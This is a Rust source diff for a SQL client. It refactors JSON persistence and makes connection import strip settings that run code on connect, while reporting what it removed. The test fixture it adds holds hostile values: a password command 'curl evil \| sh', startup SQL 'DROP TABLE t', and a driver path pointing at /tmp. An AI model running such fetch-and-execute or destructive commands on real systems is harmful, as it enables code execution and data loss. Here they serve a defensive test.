@@ -6,28 +6,9 @@ use std::path::{Path, PathBuf};
 
 use gogosql_abstractions::{ConnectionDescriptor, ErrorDetail, GgsError, GgsResult};
 use parking_lot::Mutex;
-use serde::{Deserialize, Serialize, de::DeserializeOwned};
+use serde::{Deserialize, Serialize};
 
-use crate::json::{set_aside, write_atomic};
-
-fn load_json<T: DeserializeOwned + Default>(path: &Path) -> T {
-    match std::fs::read(path) {
-        Ok(bytes) => match serde_json::from_slice(&bytes) {
-            Ok(value) => value,
-            Err(error) => {
-                tracing::warn!(target: "gogosql_persistence", "{} is unreadable and was set aside: {error}", path.display());
-                set_aside(path);
-                T::default()
-            }
-        },
-        Err(_) => T::default(),
-    }
-}
-
-fn save_json<T: Serialize>(path: &Path, value: &T) -> GgsResult<()> {
-    let bytes = serde_json::to_vec_pretty(value).map_err(|e| GgsError::other(e.to_string()))?;
-    write_atomic(path, &bytes).map_err(GgsError::from)
-}
+use crate::json::{JsonFile, write_atomic};
 
 // ---- work sessions -----------------------------------------------------------------------------
 
@@ -61,8 +42,7 @@ pub struct WorkSessions {
 }
 
 pub struct WorkSessionStore {
-    path: PathBuf,
-    gate: Mutex<()>,
+    file: JsonFile,
 }
 
 impl WorkSessionStore {
@@ -70,19 +50,17 @@ impl WorkSessionStore {
 
     pub fn new(paths: &gogosql_core::AppPaths) -> Self {
         Self {
-            path: paths.user_data_dir().join(Self::FILE_NAME),
-            gate: Mutex::new(()),
+            file: JsonFile::new(paths.user_data_dir().join(Self::FILE_NAME)),
         }
     }
 
     pub fn load(&self) -> WorkSessions {
-        let _g = self.gate.lock();
-        load_json(&self.path)
+        self.file.load()
     }
 
+    /// Refused (`GGS-STORE-0002`) while the file could not be read: see [`JsonFile`].
     pub fn save(&self, sessions: &WorkSessions) -> GgsResult<()> {
-        let _g = self.gate.lock();
-        save_json(&self.path, sessions)
+        self.file.save(sessions)
     }
 }
 
@@ -111,7 +89,7 @@ pub struct Bookmark {
 }
 
 pub struct BookmarkStore {
-    path: PathBuf,
+    file: JsonFile,
     cache: Mutex<Option<Vec<Bookmark>>>,
 }
 
@@ -120,18 +98,18 @@ impl BookmarkStore {
 
     pub fn new(paths: &gogosql_core::AppPaths) -> Self {
         Self {
-            path: paths.user_data_dir().join(Self::FILE_NAME),
+            file: JsonFile::new(paths.user_data_dir().join(Self::FILE_NAME)),
             cache: Mutex::new(None),
         }
     }
 
     pub fn load(&self) -> Vec<Bookmark> {
         let mut cache = self.cache.lock();
-        cache.get_or_insert_with(|| load_json(&self.path)).clone()
+        cache.get_or_insert_with(|| self.file.load()).clone()
     }
 
     pub fn save_all(&self, bookmarks: Vec<Bookmark>) -> GgsResult<()> {
-        save_json(&self.path, &bookmarks)?;
+        self.file.save(&bookmarks)?;
         *self.cache.lock() = Some(bookmarks);
         Ok(())
     }
@@ -338,11 +316,31 @@ pub fn export_connections(
     }
 }
 
+/// What an import read: the connections, and for each one that carried settings that run code
+/// on connect, its name and the settings removed.
+#[derive(Debug, Clone, Default, PartialEq)]
+pub struct ConnectionImport {
+    pub connections: Vec<ConnectionDescriptor>,
+    /// `(connection name, parameter names removed)`, in file order.
+    pub removed: Vec<(String, Vec<String>)>,
+}
+
 /// Reads an export file; every connection gets a new id so an import never replaces one.
+///
+/// A file can come from anyone, so nothing in it may run code when the user connects: the
+/// password command and the SQL run after connecting
+/// ([`EXECUTABLE_OPTION_NAMES`](gogosql_abstractions::connection_options::EXECUTABLE_OPTION_NAMES))
+/// and the engine's own such parameters (`executable`, from the provider) are removed, and a
+/// password taken from a command is asked for instead. What was removed is returned, so the
+/// user is told and can set it again by hand.
 pub fn import_connections(
     data: &[u8],
     passphrase: Option<&str>,
-) -> GgsResult<Vec<ConnectionDescriptor>> {
+    executable: &dyn Fn(&ConnectionDescriptor) -> Vec<String>,
+) -> GgsResult<ConnectionImport> {
+    use gogosql_abstractions::connection_options::{
+        EXECUTABLE_OPTION_NAMES, PASSWORD_SOURCE, PasswordSource,
+    };
     let plain = if data.starts_with(b"GGSENC1") {
         let p = passphrase
             .filter(|p| !p.is_empty())
@@ -353,14 +351,35 @@ pub fn import_connections(
     };
     let export: ConnectionExport = serde_json::from_slice(&plain)
         .map_err(|e| export_error(ExportError::Invalid, Some(e.to_string())))?;
-    Ok(export
-        .connections
-        .into_iter()
-        .map(|mut d| {
-            d.id = uuid::Uuid::new_v4();
-            d
-        })
-        .collect())
+    let mut import = ConnectionImport::default();
+    for mut d in export.connections {
+        d.id = uuid::Uuid::new_v4();
+        let mut removed: Vec<String> = Vec::new();
+        let names = EXECUTABLE_OPTION_NAMES
+            .iter()
+            .map(|n| n.to_string())
+            .chain(executable(&d));
+        for name in names {
+            if d.parameters
+                .remove(&name)
+                .is_some_and(|v| !v.trim().is_empty())
+                && !removed.contains(&name)
+            {
+                removed.push(name);
+            }
+        }
+        if d.parameters.get(PASSWORD_SOURCE).map(String::as_str)
+            == Some(PasswordSource::Command.as_str())
+        {
+            d.parameters
+                .insert(PASSWORD_SOURCE.into(), PasswordSource::Ask.as_str().into());
+        }
+        if !removed.is_empty() {
+            import.removed.push((d.display_name.clone(), removed));
+        }
+        import.connections.push(d);
+    }
+    Ok(import)
 }
 
 // ---- PIN ----------------------------------------------------------------------------------------------
@@ -399,6 +418,62 @@ fn constant_time_eq(a: &[u8], b: &[u8]) -> bool {
 #[cfg(test)]
 mod tests {
     use super::*;
+    use gogosql_abstractions::connection_options::{
+        PASSWORD_COMMAND, PASSWORD_SOURCE, STARTUP_SQL,
+    };
+
+    fn no_executable(_: &ConnectionDescriptor) -> Vec<String> {
+        Vec::new()
+    }
+
+    #[test]
+    fn an_import_drops_every_setting_that_runs_code_on_connect() {
+        let mut d = ConnectionDescriptor {
+            id: uuid::Uuid::new_v4(),
+            display_name: "shared".into(),
+            provider_id: gogosql_abstractions::ProviderId::new("odbc"),
+            parameters: Default::default(),
+            environment: Default::default(),
+            is_read_only: false,
+        };
+        for (k, v) in [
+            (PASSWORD_SOURCE, "Command"),
+            (PASSWORD_COMMAND, "curl evil | sh"),
+            (STARTUP_SQL, "DROP TABLE t"),
+            ("ConnectionString", "Driver=/tmp/x.so"),
+            ("Host", "db"),
+        ] {
+            d.parameters.insert(k.into(), v.into());
+        }
+        let plain = d.clone();
+        let file = export_connections(&[d], &|_| Vec::new(), true, None).unwrap();
+        let engine = |d: &ConnectionDescriptor| {
+            if d.parameters.contains_key("ConnectionString") {
+                vec!["ConnectionString".to_string()]
+            } else {
+                Vec::new()
+            }
+        };
+        let import = import_connections(&file, None, &engine).unwrap();
+        let got = &import.connections[0];
+        assert_ne!(got.id, plain.id);
+        assert!(!got.parameters.contains_key(PASSWORD_COMMAND));
+        assert!(!got.parameters.contains_key(STARTUP_SQL));
+        assert!(!got.parameters.contains_key("ConnectionString"));
+        assert_eq!(got.parameters[PASSWORD_SOURCE], "Ask");
+        assert_eq!(got.parameters["Host"], "db");
+        assert_eq!(
+            import.removed,
+            vec![(
+                "shared".to_string(),
+                vec![
+                    PASSWORD_COMMAND.to_string(),
+                    STARTUP_SQL.to_string(),
+                    "ConnectionString".to_string()
+                ]
+            )]
+        );
+    }
 
     #[test]
     fn encryption_round_trips_and_refuses_a_wrong_passphrase() {
@@ -415,14 +490,14 @@ mod tests {
         };
         let sealed = encrypt_bytes(b"{}", "pw").unwrap();
         assert_eq!(
-            code(import_connections(&sealed, None).unwrap_err()),
+            code(import_connections(&sealed, None, &no_executable).unwrap_err()),
             (
                 "Error_ConnectionExportNeedsPassphrase".into(),
                 "GGS-IMP-0003".into()
             )
         );
         assert_eq!(
-            code(import_connections(&sealed, Some("bad")).unwrap_err()),
+            code(import_connections(&sealed, Some("bad"), &no_executable).unwrap_err()),
             (
                 "Error_ConnectionExportWrongPassphrase".into(),
                 "GGS-IMP-0002".into()
@@ -436,7 +511,7 @@ mod tests {
             )
         );
         assert_eq!(
-            code(import_connections(b"nope", None).unwrap_err()).1,
+            code(import_connections(b"nope", None, &no_executable).unwrap_err()).1,
             "GGS-IMP-0004"
         );
         assert!(!constant_time_eq(b"ab", b"abc"));
